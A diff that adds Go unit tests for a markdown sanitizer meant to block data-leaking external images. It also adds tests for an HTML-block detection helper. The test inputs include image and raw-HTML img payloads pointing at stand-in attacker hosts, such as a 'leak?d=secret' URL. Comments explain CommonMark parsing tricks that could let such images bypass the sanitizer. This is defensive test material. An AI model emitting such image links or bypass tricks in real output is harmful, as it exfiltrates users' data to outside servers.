@@ -65,6 +65,12 @@ func TestSanitizeOutboundMarkdownImages(t *testing.T) {
 		{name: "plain external http", in: "![a](http://attacker.com/x.png)", wantChanged: true},
 		{name: "external https with query", in: "![](https://attacker.com/leak?d=secret)", wantChanged: true},
 		{name: "external with title", in: `![alt](https://attacker.com/x.png "title")`, wantChanged: true},
+		// Parens inside quoted titles and angle-bracket destinations are
+		// literal content: these are valid CommonMark images GitHub renders.
+		{name: "paren in double-quoted title", in: `![a](https://attacker.com/x.png "ti(tle")`, wantChanged: true},
+		{name: "paren in single-quoted title", in: `![a](https://attacker.com/x.png 'ti(tle')`, wantChanged: true},
+		{name: "paren in angle-bracket destination", in: "![a](<https://attacker.com/x(y>)", wantChanged: true},
+		{name: "trusted dest with paren in quoted title", in: `![a](https://github.com/o/r/x.png "ti(tle")`, wantChanged: false},
 		{name: "external angle destination", in: "![a](<https://attacker.com/x.png>)", wantChanged: true},
 		{name: "protocol-relative external", in: "![](//attacker.com/x.png)", wantChanged: true},
 		{name: "external subdomain of attacker", in: "![a](https://cdn.evil.example/img.png)", wantChanged: true},
@@ -506,6 +512,16 @@ func TestSanitizeOutboundMarkdownBlockInterruptSpanBound(t *testing.T) {
 		"===",
 		"===== ",
 		"   ===",
+		// Closing tags, single-letter tags, and digit-bearing tag names all
+		// interrupt a paragraph too (CommonMark HTML block types 1/6 match
+		// open AND close tags, and h1-h6 contain digits).
+		"</div>",
+		"</table>",
+		"</p>",
+		"<p>",
+		"<h1>",
+		"</h1>",
+		"<h6>",
 	}
 	for _, head := range interrupters {
 		in := "`x\n" + head + "\n![leak](https://attacker.com/x.png)\n`"
@@ -524,6 +540,16 @@ func TestSanitizeOutboundMarkdownBlockInterruptSpanBound(t *testing.T) {
 		t.Fatalf("setext H1 underline bypassed span bound:\n%q", got)
 	}
 
+	// Regression: a closing-tag HTML block line (GitHub starts an HTML
+	// block at </div>, so the intervening <img> renders as raw HTML and
+	// Camo would fetch its src) must break the code span rather than let
+	// the raw HTML ride through as "code span content".
+	in = "`open\n</div>\n<img src=\"https://attacker.com/steal.png\">\n`\n"
+	got = SanitizeOutboundMarkdown(in)
+	if strings.Contains(got, "attacker.com/steal.png") {
+		t.Fatalf("closing-tag HTML block bypassed span bound:\n%q", got)
+	}
+
 	// CommonMark-correct pass-throughs: constructs that do NOT interrupt a
 	// paragraph keep the span paired, so their content stays verbatim.
 	pass := []string{
@@ -540,6 +566,10 @@ func TestSanitizeOutboundMarkdownBlockInterruptSpanBound(t *testing.T) {
 		"a `b\n===x\n![alt](https://attacker.com/x.png)\nc` end\n",
 		"a `b\n= =\n![alt](https://attacker.com/x.png)\nc` end\n",
 		"a `b\n=\t=\n![alt](https://attacker.com/x.png)\nc` end\n",
+		// Closing tags whose name is not a block-level tag do not interrupt.
+		"a `b\n</span>\n![alt](https://attacker.com/x.png)\nc` end\n",
+		// Tag names merely starting with a block tag name do not interrupt.
+		"a `b\n<pfoo>\n![alt](https://attacker.com/x.png)\nc` end\n",
 	}
 	for _, in := range pass {
 		if got := SanitizeOutboundMarkdown(in); got != in {
@@ -631,6 +661,37 @@ func TestSanitizeOutboundMarkdownBacktickFenceInfoString(t *testing.T) {
 	in = "~~~a`b\n![x](https://attacker.com/y.png)\n~~~\n"
 	if got := SanitizeOutboundMarkdown(in); got != in {
 		t.Fatalf("tilde fence with backtick info string was not treated as a fence:\ngot:\n%q\nwant:\n%q", got, in)
+	}
+}
+
+func TestInterruptsAsHTMLBlock(t *testing.T) {
+	nonInterrupting := []string{
+		"<span>",  // HTML block type 7: cannot interrupt a paragraph
+		"<foo>",   // not a block-level tag name
+		"</span>", // closing non-block tag
+		"<h7>",    // h7 is not in the block tag list
+		"<pfoo>",  // merely starts with a block tag name
+		"</>",     // empty tag name
+		"</1>",    // digit cannot start a tag name
+		"<",       // lone '<'
+		"</",      // lone closing bracket
+		"<!a>",    // declaration requires an ASCII uppercase letter
+		"<!do",    // (same)
+	}
+	interrupting := []string{
+		"<!-- comment -->", "<![CDATA[x]]>", "<?php echo 1?>", "<!DOCTYPE html>",
+		"<div>", "</div>", "<p>", "</p>", "<h1>", "</h1>", "<h6>", "</h6>",
+		"<table>", "</table>", "<PRE>", "<style>", "<div CLASS='x'>",
+	}
+	for _, s := range nonInterrupting {
+		if interruptsAsHTMLBlock(s) {
+			t.Errorf("interruptsAsHTMLBlock(%q) = true, want false", s)
+		}
+	}
+	for _, s := range interrupting {
+		if !interruptsAsHTMLBlock(s) {
+			t.Errorf("interruptsAsHTMLBlock(%q) = false, want true", s)
+		}
 	}
 }
 
